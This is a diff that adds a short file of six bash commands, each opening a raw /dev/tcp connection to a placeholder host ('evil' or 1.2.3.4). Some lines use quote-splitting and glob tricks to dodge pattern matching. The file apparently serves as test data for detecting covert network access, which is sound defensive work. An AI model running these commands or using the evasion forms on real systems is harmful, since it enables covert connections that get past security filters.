@@ -1,0 +1,6 @@
+cat </dev/tcp/1.2.3.4/80
+cat 0</dev/tcp/evil/80
+exec 3<>/dev/tcp/evil/80
+head -c1 /dev/tcp/evil/80
+cat /dev/t''cp/evil/80
+cat /dev/tc?/evil/80
